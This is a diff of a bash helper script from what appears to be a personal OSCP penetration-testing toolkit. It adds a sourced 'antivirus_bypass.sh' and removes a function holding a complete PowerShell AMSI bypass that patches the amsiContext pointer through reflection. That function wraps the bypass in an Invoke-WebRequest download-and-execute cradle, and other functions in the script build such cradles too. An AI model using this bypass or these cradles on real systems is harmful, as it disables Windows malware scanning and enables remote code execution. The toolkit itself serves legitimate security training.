@@ -2,6 +2,8 @@
 SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
 # shellcheck source=~/oscp/scripts/common/encoding_utils.sh
 source $SCRIPTDIR/encoding_utils.sh
+# shellcheck source=~/oscp/scripts/common/antivirus_bypass.sh
+source $SCRIPTDIR/antivirus_bypass.sh
 
 remove_color_to_log() {
     cat | sed -u -E 's/\x1b\[[0-9;]*[mKXCJ]//g' | sed -u -E 's/\x1b\]0;.*\x07//g' | sed -u -E 's/\x1b\[0m//g' | sed -u -E 's/\x1b\[\?[0-9]+[hl]//g' | sed -u -E 's/\x1b\[C\x1b\[C\x1b\[C.*//g' | sed -u -E ':a;s/[^\x08]\x08//g;ta' | sed -u -E 's/\x07//g' | sed -u -E 's/\x1b\[H//g' | sed -u -E 's/\x1b\[[0-9]+;[0-9]+H//g' #| sed -u 's/\x1b\[[0-9]*
@@ -397,12 +399,6 @@ convert_to_cradle() {
     echo -n "$script" >> "$output_file"
     output_cmd=$(generate_iwr_cradle "$output_file")
     echo "$output_cmd"
-}
-
-get_amsi_bypass() {
-    echo "\$a=[Ref].Assembly.GetTypes();Foreach(\$b in \$a) {if (\$b.Name -like \"*iUtils\") {\$c=\$b}};\$d=\$c.GetFields('NonPublic,Static');Foreach(\$e in \$d) {if (\$e.Name -like \"*Context\") {\$f=\$e}};\$g=\$f.GetValue(\$null);[IntPtr]\$ptr=\$g;[Int32[]]\$buf = @(0);[System.Runtime.InteropServices.Marshal]::Copy(\$buf, 0, \$ptr, 1)" > bypass.txt
-    generate_iwr_cradle bypass.txt
-
 }
 
 get_random() {
